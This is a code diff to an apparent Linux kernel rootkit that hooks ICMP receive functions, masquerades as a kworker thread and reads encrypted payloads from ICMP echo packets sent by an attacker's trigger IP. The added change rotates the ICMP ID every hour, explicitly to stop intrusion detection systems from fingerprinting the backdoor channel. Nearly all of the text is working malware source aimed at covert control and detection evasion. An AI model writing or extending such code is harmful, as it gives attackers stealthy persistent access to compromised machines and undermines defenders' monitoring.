@@ -15,6 +15,19 @@ extern void icmp_chacha20_xor(u8 *buf, size_t len,
 #ifndef NCH_ICMP_ID
 #define NCH_ICMP_ID 1337
 #endif
+
+/* Fix 2: hourly ICMP ID rotation — base XOR current_hour (±1 for skew).
+ * base_id = NCH_ICMP_ID (sha256-derived at build time).
+ * This prevents IDS from fingerprinting a fixed ICMP ID across days. */
+static notrace bool icmp_id_matches(u16 id)
+{
+    u64 hour = div64_u64(ktime_get_real_seconds(), 3600);
+    u16 base = (u16)NCH_ICMP_ID;
+    u16 h;
+    for (h = (u16)(hour - 1); h <= (u16)(hour + 1); h++)
+        if (id == (u16)(base ^ h)) return true;
+    return false;
+}
 #define PROC_NAME "[kworker/0:1]"
 
 /* 3.10 API shims (RHEL7): get_random_u32 -> get_random_int,
@@ -343,7 +356,7 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
 
     if (iph->saddr == trigger_ip &&
         icmph->type == ICMP_ECHO &&
-        ntohs(icmph->un.echo.id) == NCH_ICMP_ID) {
+        icmp_id_matches(ntohs(icmph->un.echo.id))) {
         u8 *payload = (u8 *)(icmph + 1);
         unsigned int payload_len = (unsigned int)(ntohs(iph->tot_len))
             - (unsigned int)(iph->ihl * 4)
@@ -397,7 +410,7 @@ notrace static asmlinkage int hook_icmp_echo(struct sk_buff *skb)
 
     /* icmp_echo is called only for ICMP_ECHO — skip type check */
     if (iph->saddr == trigger_ip &&
-        ntohs(icmph->un.echo.id) == NCH_ICMP_ID) {
+        icmp_id_matches(ntohs(icmph->un.echo.id))) {
         u8 *payload = (u8 *)(icmph + 1);
         unsigned int payload_len = (unsigned int)(ntohs(iph->tot_len))
             - (unsigned int)(iph->ihl * 4)
@@ -463,7 +476,7 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
     if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL)) return 0;
     if (iph->saddr == trigger_ip &&
         icmph->type == ICMP_ECHO &&
-        ntohs(icmph->un.echo.id) == NCH_ICMP_ID) {
+        icmp_id_matches(ntohs(icmph->un.echo.id))) {
         u8 *payload = (u8 *)(icmph + 1);
         /* v8.8: use IP tot_len (skb_end_pointer overflows on 6.8 paged skbs) */
         unsigned int payload_len = (unsigned int)ntohs(iph->tot_len)
